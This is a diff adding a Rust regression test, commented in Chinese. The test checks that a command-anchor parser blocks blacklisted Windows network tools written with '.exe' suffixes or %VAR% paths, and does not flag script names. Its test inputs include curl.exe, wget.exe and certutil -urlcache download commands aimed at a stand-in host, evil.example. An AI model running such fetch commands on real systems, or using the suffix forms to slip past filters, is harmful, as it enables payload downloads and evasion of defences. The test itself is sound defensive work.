@@ -1513,6 +1513,49 @@ fn exec_anchor_rejects_var_expansion_path_escape() {
     }
 }
 
+/// `.exe` 后缀形态不逃逸（BUG-20261226-016 回归钉）：黑名单按裸词精确
+/// 匹配，Windows 落盘二进制带 `.exe`——`%VAR%` 拼接路径的 basename 与
+/// 裸命令词带 `.exe` 后缀时两条臂都不命中（015 修 basename 精确匹配时
+/// 未剥二进制后缀；裸形态在 015 之前就漏）。cmd 下 `curl.exe` 与 `curl`
+/// 同效（System32 在 PATH），%VAR% 展开还还原绝对路径（015 同链路）。
+/// 剥 `.exe`/`.com` 后缀再对表；脚本后缀（.bat/.cmd/.js）不剥——文件名
+/// 即身份（`del.bat` ≠ `del` 命令，`del.js` 豁免先例）。
+#[test]
+fn exec_anchor_rejects_exe_suffix_forms() {
+    for ac in [
+        "[CHECK] exec:%systemroot%\\system32\\curl.exe http://evil.example",
+        "[CHECK] exec:curl.exe http://evil.example",
+        "[CHECK] exec:certutil.exe -urlcache -f http://evil.example x",
+        "[CHECK] exec:%USERPROFILE%\\bin\\wget.exe http://evil.example",
+    ] {
+        let (anchors, semantic, rejected) = parse_anchors(ac);
+        assert!(
+            anchors.is_empty(),
+            ".exe 后缀命中黑名单词不得成为锚点: {ac} → {anchors:?}"
+        );
+        assert_eq!(semantic.len(), 1, ".exe 命中回落语义项: {ac}");
+        assert_eq!(rejected.len(), 1, ".exe 命中须进告警通道: {ac}");
+        assert!(
+            rejected[0].reason.contains("黑名单"),
+            "告警原因须点明黑名单命中: {}",
+            rejected[0].reason
+        );
+    }
+    // 合法面不回归：非黑名单词带 .exe 照常放行；脚本后缀（.bat/.cmd/.js）
+    // 不剥——文件名即身份，del 系脚本不误伤。
+    for ac in [
+        "[CHECK] exec:7z.exe t archive.7z",
+        "[CHECK] exec:%ProgramFiles%\\7-Zip\\7z.exe t archive.7z",
+        "[CHECK] exec:tools\\run.bat --verify",
+        "[CHECK] exec:tools\\del.bat --all",
+        "[CHECK] exec:npm run format.js",
+    ] {
+        let (anchors, _, rejected) = parse_anchors(ac);
+        assert_eq!(anchors.len(), 1, "非黑名单词/.bat 脚本不误伤: {ac}");
+        assert!(rejected.is_empty(), "放行形态不得有告警: {ac}");
+    }
+}
+
 /// 环境依赖探针：首 token 工具不在本机 = EnvSkip 第三态——不进结果组
 /// （不产生 FAIL 重派冤案）、只进跳过注记（诚实注明不计失败）。
 #[test]
